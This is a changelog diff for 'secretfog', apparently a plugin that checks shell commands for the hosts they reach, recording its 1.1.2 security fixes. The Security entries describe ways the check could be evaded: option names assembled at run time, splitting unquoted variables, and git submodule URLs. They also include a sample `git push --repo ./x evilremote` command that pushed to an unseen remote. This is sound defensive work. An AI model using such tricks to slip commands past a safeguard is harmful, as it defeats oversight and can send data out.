@@ -4,13 +4,17 @@ All notable changes to this project are documented here. The format follows
 [Keep a Changelog](https://keepachangelog.com/en/1.1.0/) and the project uses
 [Semantic Versioning](https://semver.org/).
 
-## [Unreleased]
+## [1.1.2] - 2026-12-05
 
 ### Security
 
 - An option whose name is built at run time (`"--e$(printf x)ecute=…"`, `"-$(printf t)"`) or an unquoted variable or substitution that may split into options (`$OPTS`, `cp -b$X`) is refused in the readers of every tool secretfog knows, the database clients and the file-writing commands included. Quoting is read per expansion (`""$X` still splits, and so do `"$@"` and `"${a[@]}"`), and a word that is only a variable (`"$OPT"`, `"$DATABASE_URL"`) is refused where an option could stand, since it may hold one. A quoted variable as an option's value (`-d "$BODY"`, `-d"$BODY"`) is still fine.
 - git with submodules (`--recursive`, `--recurse-submodules`, `--remote-submodules`, `-c submodule.*`) is refused: their URLs are in the repository, not the command.
 - git refuses an option it does not know when any word follows it, not only an address: `git push --repo ./x evilremote` read `./x` as a local path while git pushed to `evilremote`.
+
+### Changed
+
+- The README's security model now opens by saying the host check is a best-effort reader of command text, and that a parser gap can be reported through private vulnerability reporting.
 
 ## [1.1.1] - 2026-12-05
 
@@ -73,6 +77,7 @@ First public release.
 - The Turkish tag of earlier private versions still opens.
 - Test suite (67 tests) run by `claude plugin test`, and CI on Ubuntu and macOS.
 
+[1.1.2]: https://github.com/halilberkayy/secretfog/releases/tag/v1.1.2
 [1.1.1]: https://github.com/halilberkayy/secretfog/releases/tag/v1.1.1
 [1.1.0]: https://github.com/halilberkayy/secretfog/releases/tag/v1.1.0
 [1.0.1]: https://github.com/halilberkayy/secretfog/releases/tag/v1.0.1
